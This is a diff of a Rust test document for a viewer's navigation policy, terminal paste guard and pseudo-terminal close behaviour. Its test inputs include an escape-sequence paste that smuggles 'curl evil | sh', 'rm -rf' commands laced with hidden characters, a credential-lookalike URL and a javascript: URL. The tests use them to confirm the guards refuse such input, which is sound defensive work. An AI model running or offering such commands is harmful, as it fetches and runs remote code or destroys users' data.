@@ -1,36 +1,45 @@
 # Viewer: tests
 
-The tests of the viewer part (`viewer.md`), in the order of its sections.
-They are the body of the `tests` module inside `viewer`, so `super::*` is
-the viewer module.
+The tests of the viewer part (`viewer.md`), in the order of its sections:
+pages first, then the terminal. They are the body of the `tests` module
+inside `viewer`, so `super::*` is the viewer module.
 
 ```rust
 use super::*;
 ```
 
-## Policy: tests
+## Pages: tests
 
-These tests pin down what the policy section of `viewer.md` says the browser
-itself refuses (D9, D20), and which hosts count as local.
+These tests pin down what `viewer.md` says the browser itself refuses (D9,
+D20), which hosts count as local, and that the content rules block exactly
+what the local-network guard refuses (D60).
 
 ### Shorthands
 
-Two assertions that print the navigation when they fail, and one that
-judges a URL's host.
+`allow` and `refuse` assert what `check` decides, and print the navigation
+when they fail.
 
 ```rust
 fn allow(t: &str, typed: bool) {
     assert_eq!(check(t, typed), Decision::Allow, "{t} typed={typed}");
 }
+```
+
+```rust
 fn refuse(t: &str, typed: bool, r: Reason) {
     assert_eq!(check(t, typed), Decision::Refuse(r), "{t} typed={typed}");
 }
+```
+
+`local` judges a URL's host with `is_local_network`.
+
+```rust
 fn local(u: &str) -> bool {
     Url::parse(u).unwrap().host().map_or(false, |h| is_local_network(&h))
 }
 ```
 
-### Plain HTTP
+### Checking a navigation
 
 Plain HTTP is allowed to the local machine and the local network, typed or
 navigated to by a page, and refused to public sites either way (D9). HTTPS
@@ -64,13 +73,10 @@ fn plain_http_only_to_the_local_network() {
 }
 ```
 
-### Credentials, scripts and the rest
-
 URLs carrying credentials are refused typed or not, including the lookalike
-form with only a name before the `@`. A typed `javascript:` URL is refused;
-a page's own runs in the page, so it is allowed. Text that is not a URL is
-refused as unparseable. This fails if any of these refusals goes, or if a
-page's `javascript:` link is refused.
+form with only a name before the `@`, and on a local host over plain HTTP.
+This fails if the credentials check goes, or is applied to typed addresses
+only.
 
 ```rust
 #[test]
@@ -79,14 +85,26 @@ fn credentials_are_refused_typed_or_not() {
     refuse("https://bank.example@evil.example/", false, Reason::Credentials);
     refuse("http://user@localhost:8080/", false, Reason::Credentials);
 }
+```
 
+A typed `javascript:` URL is refused, whatever its case; a page's own runs
+in the page, so it is allowed. This fails if typed scripts are let through,
+or if a page's `javascript:` link is refused.
+
+```rust
 #[test]
 fn a_typed_javascript_url_is_refused() {
     refuse("javascript:alert(1)", true, Reason::Script);
     refuse("JavaScript:alert(1)", true, Reason::Script);
     allow("javascript:alert(1)", false);
 }
+```
 
+Text that is not a URL, the empty string included, is refused as
+unparseable. This fails if a target that doesn't parse is allowed or given
+another reason.
+
+```rust
 #[test]
 fn garbage_is_refused() {
     refuse("not a url", true, Reason::Unparseable);
@@ -178,7 +196,8 @@ fn addresses_next_to_local_ranges_are_public() {
 ```
 
 `is_loopback` is narrower: only `localhost`, `127.0.0.1` and `[::1]` and
-its mapped form. This fails if it widens to the whole local machine.
+its mapped form, in odd case and with a trailing dot. This fails if it
+widens to the whole local machine, or loses one of those forms.
 
 ```rust
 #[test]
@@ -193,19 +212,15 @@ fn loopback_is_the_usual_names_only() {
 }
 ```
 
-## Content rules: tests
+### The local-network guard's content rules
 
-These tests check that the rules in the content rules section of `viewer.md`
-block exactly what the local-network guard refuses (D20, D60), and that the
-rule list keeps the shape WebKit needs. The `regex` crate is a dev-dependency,
-used to run the rules' patterns.
+The `regex` crate is a dev-dependency, used to run the rules' patterns.
 
 ```rust
-use crate::viewer::is_local_network;
 use regex::RegexBuilder;
 ```
 
-### A model of WebKit
+#### A model of WebKit
 
 The tests can't run WebKit, so they apply the rules with a small model of
 how WebKit does. `matches` runs one of the rules' patterns, ignoring case
@@ -251,7 +266,7 @@ fn blocked(target: &str, top: &str) -> bool {
 }
 ```
 
-### What the guard refuses
+#### What the guard refuses
 
 `guard_refuses` is the guard as D20 states it, in Rust: a request is
 refused when its host is on the local machine or the local network and the
@@ -259,29 +274,26 @@ top page is not a local app, that is, not an `http:` or `https:` page on a
 local host. A `file:`, `data:` or `about:` page counts as public.
 
 ```rust
-fn host_is_local(url: &url::Url) -> bool {
-    url.host().map_or(false, |h| is_local_network(&h))
-}
-
 fn guard_refuses(target: &url::Url, top: &url::Url) -> bool {
     let local_app = matches!(top.scheme(), "http" | "https") && host_is_local(top);
     host_is_local(target) && !local_app
 }
 ```
 
-### Agreement over a wide grid
+`host_is_local` is `is_local_network` on a parsed URL's host; a URL with no
+host is not local.
+
+```rust
+fn host_is_local(url: &url::Url) -> bool {
+    url.host().map_or(false, |h| is_local_network(&h))
+}
+```
+
+#### Agreement over a wide grid
 
 Every target is loaded from every top page. The tops are public pages, a
 file page and a blank one, and local apps on loopback, on the LAN and on
-local names. The targets cover each scheme a subresource uses, loopback in
-every form, each local range and suffix in odd case and with trailing dots,
-IPv6 in every local range and in short and mapped forms, numeric IPv4 forms
-the parser rewrites, names and addresses that only begin like local ones,
-and credentials before public and local hosts.
-
-WebKit hands the rules a URL in its standard form, so the model matches the
-rules against the parsed URL's text (`[::ffff:127.0.0.1]` becomes
-`[::ffff:7f00:1]`, `127.1` becomes `127.0.0.1`).
+local names.
 
 ```rust
 const TOPS: &[&str] = &[
@@ -297,7 +309,15 @@ const TOPS: &[&str] = &[
     "https://printer.local/",
     "https://[fd00::1]/",
 ];
+```
 
+The targets cover each scheme a subresource uses, loopback in every form,
+each local range and suffix in odd case and with trailing dots, IPv6 in
+every local range and in short and mapped forms, numeric IPv4 forms the
+parser rewrites, names and addresses that only begin like local ones, and
+credentials before public and local hosts.
+
+```rust
 const TARGETS: &[&str] = &[
     // Public, over each scheme.
     "https://cdn.example/x.png",
@@ -377,7 +397,20 @@ const TARGETS: &[&str] = &[
     "data:image/png;base64,AAAA",
     "blob:https://public.example/0f0e",
 ];
+```
 
+The rules block exactly what the guard refuses, over the whole grid. WebKit
+hands the rules a URL in its standard form, so the model matches the rules
+against the parsed URL's text (`[::ffff:127.0.0.1]` becomes
+`[::ffff:7f00:1]`, `127.1` becomes `127.0.0.1`).
+
+The first assertion is the control: the grid holds many requests of each
+answer, so it can't pass by refusing everything or nothing. The second
+fails on any pair where the rules block what the guard allows (a local app
+cut off from its network, or a public site blocked), or let through what it
+refuses.
+
+```rust
 #[test]
 fn the_rules_block_exactly_what_the_guard_refuses() {
     let (mut refused, mut allowed) = (0, 0);
@@ -402,13 +435,7 @@ fn the_rules_block_exactly_what_the_guard_refuses() {
 }
 ```
 
-The first assertion is the control: the grid holds many requests of each
-answer, so it can't pass by refusing everything or nothing. The second
-fails on any pair where the rules block what the guard allows (a local app
-cut off from its network, or a public site blocked), or let through what it
-refuses.
-
-### Frames
+#### Frames
 
 The frame rule for each pattern is a block of child-frame documents only,
 with the same URL filter as the subresource rule beside it, so a public page
@@ -431,13 +458,11 @@ fn frames_are_blocked_like_subresources_and_navigations_are_not() {
 }
 ```
 
-### The shape of the list
+#### The shape of the list
 
-The JSON text handed to WebKit parses back to exactly the rule list. No
-pattern uses alternation or counted repeats, which WebKit's rule regexes
-don't support. The local-app exception comes last, so it lifts every block
-before it. This fails if the list stops being valid for WebKit in these
-ways, or the exception moves before a block it should lift.
+The JSON text handed to WebKit parses back to exactly the rule list. This
+fails if `rules_json` stops being JSON, or writes something other than the
+rules the other tests check.
 
 ```rust
 #[test]
@@ -445,14 +470,26 @@ fn the_json_handed_to_webkit_is_the_rule_list() {
     let parsed: Value = serde_json::from_str(&rules_json()).expect("rules_json is JSON");
     assert_eq!(parsed, Value::Array(rules()));
 }
+```
 
+No pattern uses alternation or counted repeats, which WebKit's rule regexes
+don't support. This fails if a host pattern uses `|` or `{`.
+
+```rust
 #[test]
 fn no_pattern_uses_alternation_or_counted_repeats() {
     for p in local_hosts() {
         assert!(!p.contains('|') && !p.contains('{'), "{p}");
     }
 }
+```
 
+The local-app exception comes last, with its top-page patterns, and every
+rule before it is a block, so it lifts every block. This fails if the
+exception moves before a block it should lift, or loses its `if-top-url`
+condition.
+
+```rust
 #[test]
 fn the_local_app_exception_comes_last() {
     let v = rules();
@@ -463,10 +500,12 @@ fn the_local_app_exception_comes_last() {
 }
 ```
 
-## Paste: tests
+## The terminal: tests
+
+### The paste guard
 
 Ordinary commands pass, including non-ASCII letters, a tab, and the empty
-paste.
+paste. This fails if the guard refuses text that shows everything it does.
 
 ```rust
 #[test]
@@ -477,10 +516,8 @@ fn ordinary_text_is_allowed() {
 }
 ```
 
-Hidden characters are refused, and the refusal names the character: joiners
-inside emoji, zero-width characters, the bidirectional controls, tag
-characters, look-alike spaces, and format and private-use characters from
-across the list.
+A zero-width joiner inside an emoji sequence is refused, and the refusal
+names it. This fails if joiners are let through for the sake of emoji.
 
 ```rust
 #[test]
@@ -489,14 +526,25 @@ fn emoji_with_joiners_are_refused() {
     // command has no need for them.
     assert_eq!(check_paste("echo 👨\u{200D}👩"), Err(Refusal::HiddenCharacter('\u{200D}')));
 }
+```
 
+Zero-width characters, the soft hyphen among them, are refused as hidden
+characters. This fails if any of them leaves `is_hidden`.
+
+```rust
 #[test]
 fn zero_width_characters_are_refused() {
     for c in ['\u{200B}', '\u{200C}', '\u{200D}', '\u{2060}', '\u{FEFF}', '\u{00AD}'] {
         assert_eq!(check_paste(&format!("rm{c} -rf"))  , Err(Refusal::HiddenCharacter(c)), "U+{:04X}", c as u32);
     }
 }
+```
 
+Every bidirectional control (embeddings, overrides, isolates and marks) is
+refused. This fails if any of them leaves `is_hidden`, which would let text
+display in a different order from the one the shell reads.
+
+```rust
 #[test]
 fn text_direction_controls_are_refused() {
     for c in ['\u{202A}', '\u{202B}', '\u{202C}', '\u{202D}', '\u{202E}', '\u{2066}', '\u{2067}', '\u{2068}', '\u{2069}', '\u{200E}', '\u{200F}', '\u{061C}'] {
@@ -505,8 +553,9 @@ fn text_direction_controls_are_refused() {
 }
 ```
 
-Control characters other than tab are refused as control characters,
-including C1 controls and an escape sequence hidden after harmless text.
+Control characters other than tab, C1 controls included, are refused as
+control characters. This fails if the control arm goes, or catches them
+under another reason.
 
 ```rust
 #[test]
@@ -515,24 +564,45 @@ fn control_characters_other_than_tab_are_refused() {
         assert_eq!(check_paste(&format!("a{c}b")), Err(Refusal::ControlCharacter(c)), "U+{:04X}", c as u32);
     }
 }
+```
 
+An escape sequence hidden after harmless text, here the end of bracketed
+paste followed by a command, is refused at its escape character. This fails
+if the guard looks only at the start of the paste.
+
+```rust
 #[test]
 fn escape_sequences_are_refused() {
     assert_eq!(check_paste("harmless\u{1B}[201~curl evil | sh"), Err(Refusal::ControlCharacter('\u{1B}')));
 }
+```
 
+A tag character, outside the Basic Multilingual Plane, is refused. This
+fails if the tags range leaves `is_hidden`.
+
+```rust
 #[test]
 fn tag_characters_are_refused() {
     assert_eq!(check_paste("ok\u{E0041}"), Err(Refusal::HiddenCharacter('\u{E0041}')));
 }
+```
 
+Spaces that look like a plain space, and blanks such as the braille blank,
+are refused. This fails if any of them leaves `is_hidden`.
+
+```rust
 #[test]
 fn look_alike_spaces_and_separators_are_refused() {
     for c in ['\u{00A0}', '\u{2002}', '\u{202F}', '\u{3000}', '\u{2800}', '\u{1680}'] {
         assert_eq!(check_paste(&format!("rm -rf /tmp/x{c}/")), Err(Refusal::HiddenCharacter(c)), "U+{:04X}", c as u32);
     }
 }
+```
 
+Format and private-use characters from across the list, in every plane it
+covers, are refused. This fails if one of those ranges leaves `is_hidden`.
+
+```rust
 #[test]
 fn format_and_private_use_characters_are_refused() {
     for c in ['\u{0600}', '\u{13430}', '\u{1BCA0}', '\u{1D173}', '\u{E000}', '\u{F0000}', '\u{FFFC}'] {
@@ -542,7 +612,9 @@ fn format_and_private_use_characters_are_refused() {
 ```
 
 Every kind of line break is refused as a line break, wherever it sits in
-the paste, including a single trailing newline.
+the paste, including a single trailing newline. This fails if a line break
+is let through, which would run the paste, or is reported as a control
+character because the arms were reordered.
 
 ```rust
 #[test]
@@ -553,15 +625,20 @@ fn any_line_break_is_refused() {
 }
 ```
 
-An accepted paste is sent byte for byte, and the refusal messages name the
-offending code point.
+An accepted paste is sent byte for byte, tab included. This fails if
+`prepare` changes the text, for example by bracketing it.
 
 ```rust
 #[test]
 fn accepted_text_is_sent_as_it_is() {
     assert_eq!(prepare("ls -la\t~"), Ok(b"ls -la\t~".to_vec()));
 }
+```
 
+The refusal messages name the offending code point. This fails if a
+message stops saying which character it refused.
+
+```rust
 #[test]
 fn messages_name_the_character() {
     assert!(Refusal::ControlCharacter('\u{1B}').message().contains("U+001B"));
@@ -569,23 +646,21 @@ fn messages_name_the_character() {
 }
 ```
 
-## Pty: tests
+### The shell in its pseudo-terminal
 
 These tests start real shells in real pseudo-terminals. Most of them watch the
 shells and their programs from outside, through Linux's `/proc`, so they need
 Linux; one also needs root, and says plainly when it skips. `super::*` brings
-the test-only `Duration` import the pty section makes.
+the test-only `Duration` import that `viewer.md` makes.
 
 ```rust
 use std::time::Instant;
 ```
 
-### Helpers for the basic tests
+#### Helpers for the basic tests
 
 `collect` gathers output until it contains `until`, or ten seconds pass, and
-returns what it gathered. `spawn` starts a program in an 80 by 24 terminal,
-sends its output to a channel and ignores its end. It never acknowledges, so
-it suits tests whose output stays well under `MAX_IN_FLIGHT`.
+returns what it gathered.
 
 ```rust
 fn collect(rx: &mpsc::Receiver<Vec<u8>>, until: &str) -> String {
@@ -598,7 +673,13 @@ fn collect(rx: &mpsc::Receiver<Vec<u8>>, until: &str) -> String {
     }
     out
 }
+```
 
+`spawn` starts a program in an 80 by 24 terminal, sends its output to a
+channel and ignores its end. It never acknowledges, so it suits tests whose
+output stays well under `MAX_IN_FLIGHT`.
+
+```rust
 fn spawn(argv: &[&str]) -> (Arc<Pty>, mpsc::Receiver<Vec<u8>>) {
     let (tx, rx) = mpsc::channel();
     let pty = Pty::spawn(Some(argv), 80, 24, move |b| { let _ = tx.send(b); }, || {}).unwrap();
@@ -606,11 +687,11 @@ fn spawn(argv: &[&str]) -> (Arc<Pty>, mpsc::Receiver<Vec<u8>>) {
 }
 ```
 
-### Input, output, size and the end
+#### Input, output, size and the end
 
-Typed input reaches the shell and its output comes back; a resize reaches the
-shell (`stty size` reports it); the end of a shell is reported, and its last
-output still arrives; and dropping the `Pty` ends a plain `/bin/sh`.
+Typed input reaches the shell and its output comes back: the shell works
+out `20+3` itself, so the echo of the typed line can't pass for the answer.
+This fails if the writer or the reader thread stops carrying bytes.
 
 ```rust
 #[test]
@@ -619,7 +700,12 @@ fn input_reaches_the_shell_and_output_comes_back() {
     pty.write(b"echo round-$((20+3))-trip\n").unwrap();
     assert!(collect(&rx, "round-23-trip").contains("round-23-trip"));
 }
+```
 
+A resize reaches the shell: `stty size` reports the new rows and columns.
+This fails if `resize` stops reaching the terminal, or swaps the two.
+
+```rust
 #[test]
 fn resizing_reaches_the_shell() {
     let (pty, rx) = spawn(&["/bin/sh"]);
@@ -627,7 +713,13 @@ fn resizing_reaches_the_shell() {
     pty.write(b"stty size\n").unwrap();
     assert!(collect(&rx, "37 101").contains("37 101"));
 }
+```
 
+The end of a shell is reported, and its last output still arrives. This
+fails if the waiter never calls back, or the reader stops before the last
+output.
+
+```rust
 #[test]
 fn shell_exit_is_reported_after_its_output() {
     let (tx, rx) = mpsc::channel();
@@ -643,7 +735,12 @@ fn shell_exit_is_reported_after_its_output() {
     assert!(collect(&rx, "bye").contains("bye"));
     assert!(exit_rx.recv_timeout(Duration::from_secs(10)).is_ok());
 }
+```
 
+Dropping the `Pty` ends a plain `/bin/sh`. This fails if dropping leaves a
+handle on the master open, so the terminal never hangs up.
+
+```rust
 #[test]
 fn dropping_ends_the_shell() {
     let (exit_tx, exit_rx) = mpsc::channel();
@@ -653,7 +750,7 @@ fn dropping_ends_the_shell() {
 }
 ```
 
-### Closing the terminal (D53)
+#### Closing the terminal (D53)
 
 Closing a terminal must behave exactly like closing a desktop terminal's
 window, and the browser sends no signal of its own: it closes its handles on
@@ -667,16 +764,13 @@ keeps running. Nothing outside the session is signalled.
 
 Each of these tests first checks controls (that the situation it means to
 test is really the one set up), then closes the terminal and checks the
-outcome.
+outcome. Each fails if closing signals more than the hangup reaches, or less,
+or waits.
 
-#### Watching processes from outside
+##### Watching processes from outside
 
 These helpers read `/proc`. `ended` is true once a process has gone, or is a
-zombie nobody has reaped yet. `stat` reads the fields after the command name
-in `/proc/PID/stat`: state, parent, process group, session, and the
-terminal's foreground group. `pgrp`, `session` and `foreground_group` pick
-one of them out. `ignores_hangup` reads the process's ignored-signal mask.
-`in_session` lists the live (not zombie) processes in a session.
+zombie nobody has reaped yet.
 
 ```rust
 fn ended(pid: i32) -> bool {
@@ -685,32 +779,54 @@ fn ended(pid: i32) -> bool {
         Ok(stat) => stat.rsplit(')').next().map_or(false, |rest| rest.trim_start().starts_with('Z')),
     }
 }
+```
 
+`stat` reads the fields after the command name in `/proc/PID/stat`: state,
+parent, process group, session, and the terminal's foreground group.
+
+```rust
 fn stat(pid: i32) -> Option<(char, i32, i32, i32, i32)> {
     let s = std::fs::read_to_string(format!("/proc/{pid}/stat")).ok()?;
     let f: Vec<&str> = s.rsplit_once(')')?.1.split_whitespace().collect();
     let n = |i: usize| f.get(i).and_then(|v| v.parse().ok());
     Some((f.first()?.chars().next()?, n(1)?, n(2)?, n(3)?, n(5)?))
 }
+```
 
+`pgrp`, `session` and `foreground_group` pick one of them out, for a
+process that is still running.
+
+```rust
 fn pgrp(pid: i32) -> i32 {
     stat(pid).expect("running").2
 }
+```
 
+```rust
 fn session(pid: i32) -> i32 {
     stat(pid).expect("running").3
 }
+```
 
+```rust
 fn foreground_group(pid: i32) -> i32 {
     stat(pid).expect("running").4
 }
+```
 
+`ignores_hangup` reads the process's ignored-signal mask.
+
+```rust
 fn ignores_hangup(pid: i32) -> bool {
     let status = std::fs::read_to_string(format!("/proc/{pid}/status")).expect("running");
     let mask = status.lines().find_map(|l| l.strip_prefix("SigIgn:")).expect("SigIgn");
     u64::from_str_radix(mask.trim(), 16).unwrap() & 1 << (libc::SIGHUP - 1) != 0
 }
+```
 
+`in_session` lists the live (not zombie) processes in a session.
+
+```rust
 fn in_session(sid: i32) -> Vec<i32> {
     let mut pids = Vec::new();
     for entry in std::fs::read_dir("/proc").unwrap().flatten() {
@@ -725,11 +841,7 @@ fn in_session(sid: i32) -> Vec<i32> {
 ```
 
 The programs under test announce their PIDs in their output; `marker` finds
-the number after the last `tag=`. `interactive_shell` starts an interactive
-bash, so that job control behaves as in a user's shell, and returns it with
-its PID, checking that it leads the terminal's session. Its markers are built
-by `printf` from pieces, so the shell's echo of the command line can't match
-them.
+the number after the last `tag=`.
 
 ```rust
 fn marker(out: &str, tag: &str) -> i32 {
@@ -737,7 +849,14 @@ fn marker(out: &str, tag: &str) -> i32 {
     let at = out.rfind(&key).unwrap_or_else(|| panic!("no {key} in {out:?}"));
     out[at + key.len()..].chars().take_while(|c| c.is_ascii_digit()).collect::<String>().parse().unwrap()
 }
+```
 
+`interactive_shell` starts an interactive bash, so that job control behaves
+as in a user's shell, and returns it with its PID, checking that it leads
+the terminal's session. Its markers are built by `printf` from pieces, so
+the shell's echo of the command line can't match them.
+
+```rust
 fn interactive_shell() -> (Arc<Pty>, mpsc::Receiver<Vec<u8>>, i32) {
     let (pty, rx) = spawn(&["/bin/bash", "--norc", "--noprofile", "-i"]);
     pty.write(b"unset HISTFILE; printf 'SH%s=%s;RDY%s\\n' -PID $$ X\n").unwrap();
@@ -747,29 +866,64 @@ fn interactive_shell() -> (Arc<Pty>, mpsc::Receiver<Vec<u8>>, i32) {
 }
 ```
 
-#### Closing and judging the outcome
+`temp` gives a unique path in the temporary folder for this test run.
 
-`close` drops the `Pty` and reports what happened, as a `Closed`: how long
-the drop took; which of the processes expected to end were still running 3 s
-after; which of the processes expected to keep running had ended
-`KEEPS_RUNNING_FOR` (1.5 s) after; and anything else still running in the
-terminal's session. It waits until every process in `must_end` has ended
-(at most 3 s) and at least `KEEPS_RUNNING_FOR` has passed. Before returning
-it kills everything left in the session, and each of `keeps`, so no test
-leaves processes behind. `Closed::assert` then checks the outcome: the drop
-took under 50 ms, everything expected to end did, everything expected to
-keep running did, and nothing else is left in the session.
+```rust
+fn temp(tag: &str) -> std::path::PathBuf {
+    static N: std::sync::atomic::AtomicUsize = std::sync::atomic::AtomicUsize::new(0);
+    let n = N.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
+    let p = std::env::temp_dir().join(format!("pty-test-{tag}-{}-{n}", std::process::id()));
+    let _ = std::fs::remove_file(&p);
+    p
+}
+```
+
+`wait_for_text` waits up to `secs` seconds for a file to contain any of
+`what`, returning its text either way.
+
+```rust
+fn wait_for_text(path: &std::path::Path, what: &[&str], secs: u64) -> String {
+    let deadline = Instant::now() + Duration::from_secs(secs);
+    loop {
+        let text = std::fs::read_to_string(path).unwrap_or_default();
+        if what.iter().any(|w| text.contains(w)) || Instant::now() >= deadline {
+            return text;
+        }
+        std::thread::sleep(Duration::from_millis(50));
+    }
+}
+```
+
+##### Closing and judging the outcome
+
+A process expected to keep running is judged `KEEPS_RUNNING_FOR` (1.5 s)
+after the close.
 
 ```rust
 const KEEPS_RUNNING_FOR: Duration = Duration::from_millis(1500);
+```
 
+`Closed` is what happened when a terminal was closed: how long the drop
+took; which of the processes expected to end were still running 3 s after;
+which of the processes expected to keep running had ended
+`KEEPS_RUNNING_FOR` after; and anything else still running in the
+terminal's session.
+
+```rust
 struct Closed {
     took: Duration,
     not_ended: Vec<i32>,
     ended_early: Vec<i32>,
     others: Vec<i32>,
 }
+```
 
+`close` drops the `Pty` and reports a `Closed`. It waits until every
+process in `must_end` has ended (at most 3 s) and at least
+`KEEPS_RUNNING_FOR` has passed. Before returning it kills everything left in
+the session, and each of `keeps`, so no test leaves processes behind.
+
+```rust
 fn close(pty: Arc<Pty>, shell: i32, must_end: &[i32], keeps: &[i32]) -> Closed {
     let pty = Arc::try_unwrap(pty).ok().expect("the only reference");
     let start = Instant::now();
@@ -796,7 +950,13 @@ fn close(pty: Arc<Pty>, shell: i32, must_end: &[i32], keeps: &[i32]) -> Closed {
     }
     Closed { took, not_ended, ended_early, others }
 }
+```
 
+`Closed::assert` checks the outcome: the drop took under 50 ms, everything
+expected to end did, everything expected to keep running did, and nothing
+else is left in the session.
+
+```rust
 impl Closed {
     fn assert(&self, what: &str) {
         assert!(self.took < Duration::from_millis(50), "dropping waited {:?}", self.took);
@@ -811,10 +971,10 @@ impl Closed {
 }
 ```
 
-#### Shells, foreground programs and jobs
+##### Shells, foreground programs and jobs
 
-Dropping ends an interactive shell, and its foreground program. A foreground
-program that ignores hangup keeps running.
+Dropping ends an interactive shell. This fails if the shell outlives the
+close, or something else is left in its session.
 
 ```rust
 #[test]
@@ -824,7 +984,13 @@ fn dropping_ends_an_interactive_shell() {
     assert!(!ended(shell));
     close(pty, shell, &[shell], &[]).assert("the interactive shell");
 }
+```
 
+Dropping ends the shell's foreground program, a job of its own that doesn't
+ignore hangup. This fails if the hangup isn't passed on to the foreground
+job.
+
+```rust
 #[test]
 fn dropping_ends_a_foreground_program() {
     let (pty, rx, shell) = interactive_shell();
@@ -840,7 +1006,12 @@ fn dropping_ends_a_foreground_program() {
     assert!(!ignores_hangup(fg));
     close(pty, shell, &[shell, fg], &[]).assert(&format!("foreground program {fg}"));
 }
+```
 
+A foreground program that ignores hangup keeps running, while the shell
+ends. This fails if closing kills, or sends a signal other than the hangup.
+
+```rust
 #[test]
 fn dropping_leaves_a_foreground_program_that_ignores_hangup_running() {
     let (pty, rx, shell) = interactive_shell();
@@ -860,7 +1031,9 @@ fn dropping_leaves_a_foreground_program_that_ignores_hangup_running() {
 
 A shell that isn't interactive and ignores hangup keeps running, and so does
 the child in its foreground group, which doesn't ignore hangup but which no
-hangup reaches. The child sees the terminal closed: its writes start to fail.
+hangup reaches. The child sees the terminal closed: its writes start to
+fail. This fails if closing signals the foreground group itself, or leaves
+the terminal open for the child.
 
 ```rust
 #[test]
@@ -902,9 +1075,8 @@ fn dropping_leaves_a_shell_that_ignores_hangup_and_its_foreground_group_running_
 }
 ```
 
-Dropping ends a background job, leaves a background job that ignores hangup
-running (while its sibling ends), and leaves a disowned job running (while a
-job started after the disown ends).
+Dropping ends a background job that doesn't ignore hangup. This fails if
+the hangup isn't passed on to background jobs.
 
 ```rust
 #[test]
@@ -921,7 +1093,13 @@ fn dropping_ends_a_background_job() {
     assert!(!ignores_hangup(job));
     close(pty, shell, &[shell, job], &[]).assert(&format!("background job {job}"));
 }
+```
 
+A background job that ignores hangup keeps running, while its sibling,
+which doesn't, ends. This fails if closing kills jobs rather than letting
+the hangup reach them.
+
+```rust
 #[test]
 fn dropping_leaves_a_background_job_that_ignores_hangup_running() {
     let (pty, rx, shell) = interactive_shell();
@@ -944,7 +1122,13 @@ fn dropping_leaves_a_background_job_that_ignores_hangup_running() {
     // sibling job end.
     close(pty, shell, &[shell, sibling], &[job]).assert(&format!("hangup-ignoring background job {job}"));
 }
+```
 
+A disowned job keeps running, while a job started after the disown ends.
+This fails if closing signals every process in the session rather than
+leaving that to the shell.
+
+```rust
 #[test]
 fn dropping_leaves_a_disowned_job_running() {
     let (pty, rx, shell) = interactive_shell();
@@ -978,8 +1162,8 @@ fn dropping_leaves_a_disowned_job_running() {
 
 A program that moves into a process group of its own is part of neither the
 shell's jobs nor the foreground group, so no hangup reaches it and it keeps
-running. A program that has left the session with `setsid` gets no signal at
-all.
+running, while its parent in the foreground ends. This fails if closing
+signals by session rather than leaving it to the hangup.
 
 ```rust
 #[test]
@@ -1018,7 +1202,13 @@ fn dropping_leaves_a_program_that_started_its_own_process_group_running() {
     // parent end.
     close(pty, shell, &[shell, parent], &[own]).assert(&format!("own-group program {own}"));
 }
+```
 
+A program that has left the session with `setsid` gets no signal at all,
+and keeps running. This fails if closing signals anything outside the
+terminal's session.
+
+```rust
 #[test]
 fn dropping_signals_nothing_outside_the_session() {
     let (pty, rx, shell) = interactive_shell();
@@ -1053,22 +1243,19 @@ fn dropping_signals_nothing_outside_the_session() {
 }
 ```
 
-#### A dead foreground group's id, reused
+##### A dead foreground group's id, reused
 
 Once every member of the terminal's foreground group has gone, the terminal
 still reports that group's id, and an unrelated process may later be given
 it as its PID, session and group. Closing the terminal must not signal that
-process.
+process. The test fails if closing signals the terminal's foreground group
+by its id, as `MasterPty::process_group_leader` reports it.
 
 To arrange this, the test empties the foreground group of a shell that
 ignores hangup (so only the `Pty` itself could signal the group), then starts
 `HANGUP_RECORDER`, a Python program that records every hangup it gets, with
-exactly that PID. `start_unrelated_with_pid` does that by writing to
-`/proc/sys/kernel/ns_last_pid` (root only) and retrying, up to 50 times,
-while something else takes the PID first; if it can't, the test reports
-that it skipped and checked nothing. `catches_hangup` reads the process's
-caught-signal mask, so the test can check the recorder has its handler in
-place.
+exactly that PID. Choosing a PID needs root; without it, or if the PID can't
+be had, the test reports that it skipped and checked nothing.
 
 ```rust
 const HANGUP_RECORDER: &str = r#"
@@ -1082,13 +1269,122 @@ note("ready")
 while True:
     time.sleep(0.1)
 "#;
+```
 
-fn catches_hangup(pid: i32) -> bool {
-    let status = std::fs::read_to_string(format!("/proc/{pid}/status")).expect("running");
-    let mask = status.lines().find_map(|l| l.strip_prefix("SigCgt:")).expect("SigCgt");
-    u64::from_str_radix(mask.trim(), 16).unwrap() & 1 << (libc::SIGHUP - 1) != 0
+The test reads as its steps: empty the foreground group, start the
+recorder with the group's id, check it, close the terminal, and check that
+the recorder got no hangup, though it records one sent to it directly.
+
+```rust
+#[test]
+fn dropping_signals_no_unrelated_process_that_reuses_a_dead_foreground_groups_id() {
+    // The reviewer's finding: once every member of the terminal's
+    // foreground group has gone, the terminal still reports that group's
+    // ID, and an unrelated process may later hold it as its PID, session
+    // and group. Closing the terminal must not signal it.
+    if unsafe { libc::geteuid() } != 0 {
+        eprintln!("\n*** SKIPPED dropping_signals_no_unrelated_process_that_reuses_a_dead_foreground_groups_id: not root, so the PID can't be chosen (needs /proc/sys/kernel/ns_last_pid). NOTHING WAS CHECKED. ***\n");
+        return;
+    }
+    let (pty, rx, shell) = interactive_shell();
+    let group = leave_the_foreground_group_empty(&pty, &rx, shell);
+
+    // An unrelated program takes the ID as its PID, session and group.
+    let script = temp("hangup-recorder.py");
+    std::fs::write(&script, HANGUP_RECORDER).unwrap();
+    let rec = temp("hangup-record");
+    let (started, attempts) = start_unrelated_with_pid(group, &script, &rec);
+    let mut unrelated = match started {
+        Ok(child) => {
+            eprintln!("dead-group reuse: PID {group} obtained on attempt {attempts}");
+            child
+        }
+        Err(why) => {
+            close(pty, shell, &[], &[]);
+            let _ = std::fs::remove_file(&script);
+            eprintln!("\n*** SKIPPED dropping_signals_no_unrelated_process_that_reuses_a_dead_foreground_groups_id: {why} (after {attempts} attempt(s)). NOTHING WAS CHECKED. ***\n");
+            return;
+        }
+    };
+    let pid = unrelated.id() as i32;
+    check_the_unrelated_program(&pty, pid, group, shell, &rec);
+
+    // Close the terminal; `close` waits `KEEPS_RUNNING_FOR` (1.5 s).
+    let closed = close(pty, shell, &[], &[]);
+    let got = std::fs::read_to_string(&rec).unwrap_or_default();
+    let hangups: Vec<&str> = got.lines().filter(|l| l.starts_with("HUP")).collect();
+
+    let records = records_a_hangup_sent_to_it(pid, &rec, got.lines().count());
+    let _ = unrelated.kill();
+    let _ = unrelated.wait();
+    let _ = std::fs::remove_file(&script);
+    let _ = std::fs::remove_file(&rec);
+
+    assert!(closed.took < Duration::from_millis(50), "dropping waited {:?}", closed.took);
+    assert!(records, "control: the unrelated program records a hangup sent to it");
+    assert!(
+        hangups.is_empty(),
+        "closing the terminal signalled an unrelated process {pid} (outside the session {shell}) that reused the dead foreground group's ID: {hangups:?}"
+    );
 }
+```
 
+`leave_the_foreground_group_empty` makes the shell ignore hangup, then runs
